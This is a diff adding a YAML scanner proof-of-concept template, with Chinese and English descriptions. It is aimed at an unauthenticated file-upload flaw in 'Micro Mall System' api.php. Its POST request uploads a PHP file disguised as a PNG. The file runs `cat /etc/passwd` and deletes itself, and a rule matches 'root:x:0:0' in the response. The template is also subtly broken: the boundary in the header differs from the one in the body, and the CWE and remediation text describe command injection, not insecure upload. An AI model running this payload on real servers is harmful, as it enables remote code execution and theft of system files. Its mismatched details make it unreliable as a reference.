@@ -1,0 +1,77 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0194
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /api/api.php?mod=upload&type=1
+    Headers: 'Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryTqkdY1lCvbvpmown'
+    PostData: |-
+      ------WebKitFormBoundaryaKljzbg49Mq4ggLz
+      Content-Disposition: form-data; name="file"; filename="rce.php"
+      Content-Type: image/png
+
+      <?php system("cat /etc/passwd");unlink(__FILE__);?>
+      ------WebKitFormBoundaryaKljzbg49Mq4ggLz--
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: root:x:0:0
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - rce
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 微商城系统api.php存在文件上传漏洞
+    Description: |-
+      微商城系统 api.php 接口处存在任意文件上传漏洞，未经身份验证的攻击者可通过该漏洞在服务器端任意执行代码，写入后门，获取服务器权限，进而控制整个 web 服务器。
+      载荷里执行的是 `/etc/passwd` 内容，响应体出现其输出特征即判定——命令执行结果回显是硬证据。
+      回显特征较短，若页面本身含相同字样可能误报（请人工复核命中证据）；目标禁用该命令/无回显时应改用反连（oob）类模版。
+    Solution: 禁止把用户输入拼接进命令执行函数（`system/exec/ProcessBuilder`）；使用参数数组形式调用、对输入做白名单校验；Web 进程降权运行。
+    AffectedProducts: 指纹：body="/Mao_Public/js/jquery-2.1.1.min.js"
+  en:
+    Name: Micro Mall System api.php File Upload Vulnerability
+    Description: |-
+      The api.php endpoint of the Micro Mall System has an arbitrary file upload vulnerability; an unauthenticated attacker can use this vulnerability to execute arbitrary code on the server side, write backdoors, obtain server privileges, and further take control of the entire web server.
+      The payload outputs the content of `/etc/passwd`; it is judged positive when the response body shows its output signature — echoed command execution output is hard evidence.
+      The echoed signature is short; if the page itself contains the same text, a false positive may occur (please manually review the matched evidence); if the target disables the command or there is no echo, use an out-of-band (OOB) template instead.
+    Solution: Do not concatenate user input into command execution functions (`system/exec/ProcessBuilder`); call them in argument-array form and validate input against a whitelist; run the web process with reduced privileges.
+    AffectedProducts: 'Fingerprint: body="/Mao_Public/js/jquery-2.1.1.min.js"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
